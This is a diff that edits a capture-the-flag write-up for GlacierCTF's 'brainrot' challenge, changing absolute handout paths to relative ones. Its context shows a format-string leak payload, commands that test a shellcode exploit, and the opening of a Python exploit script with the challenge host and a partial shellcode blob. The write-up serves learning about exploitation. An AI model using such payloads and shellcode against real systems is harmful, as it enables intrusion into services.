@@ -26,7 +26,7 @@ Brainfuck program + attacker-controlled input
 
 ### Handout and execution environment
 
-I unpacked the handout under `/root/fork3/brainrot/handout` and ran my local tests with `./run.sh`. I used this Brainfuck program:
+I unpacked the challenge handout into `./handout/` and ran my local tests with `./run.sh` from that directory. I used this Brainfuck program:
 
 ```brainfuck
 ,[.,]
@@ -54,7 +54,7 @@ Path('/tmp/brainrot-leak').write_bytes(b',[.,]\n' + b'%p|' * 11 + b'\n')
 I ran it with:
 
 ```bash
-cd /root/fork3/brainrot/handout
+cd ./handout
 timeout 30s ./run.sh /tmp/brainrot-leak 2>&1 | grep -a 'Syscall::write:'
 ```
 
@@ -116,7 +116,7 @@ I checked the shellcode for `0x00`, `0x0a`, and `0x25` (NUL, newline, and `%`), 
 I saved the assembled payload as `/tmp/brainrot-exp` and tested it with the supplied runner:
 
 ```bash
-cd /root/fork3/brainrot/handout
+cd ./handout
 timeout 25s ./run.sh /tmp/brainrot-exp > /tmp/brainrot-exp.log 2>&1
 grep -aE 'Syscall::write:|Syscall [345] called|gctf\{' /tmp/brainrot-exp.log | tail -20
 ```
@@ -147,7 +147,7 @@ This was the **local placeholder flag**, not the remote result. It confirmed tha
 
 The following Python exploit combines payload construction, optional local testing, Hashcash handling, and remote submission. It uses Python's standard library and the `hashcash` command-line utility. Remote execution depends on the challenge service still being available.
 
-To reproduce the exploit, save the code as `exploit.py` and run `python3 exploit.py` with `hashcash` installed. For the local runner, use `python3 exploit.py --local`.
+To reproduce the exploit, save the code as `exploit.py` and run `python3 exploit.py` with `hashcash` installed. For the local runner, place the official challenge handout in `./handout/` alongside the script and run `python3 exploit.py --local` from that directory.
 
 ```python
 import base64
@@ -159,7 +159,7 @@ from pathlib import Path
 
 HOST = "challs.glacierctf.com"
 PORT = 13370
-HANDOUT = Path("/root/fork3/brainrot/handout")
+HANDOUT = Path("./handout").resolve()
 
 SHELLCODE = bytes.fromhex("""
 31 c0 b0 67 50
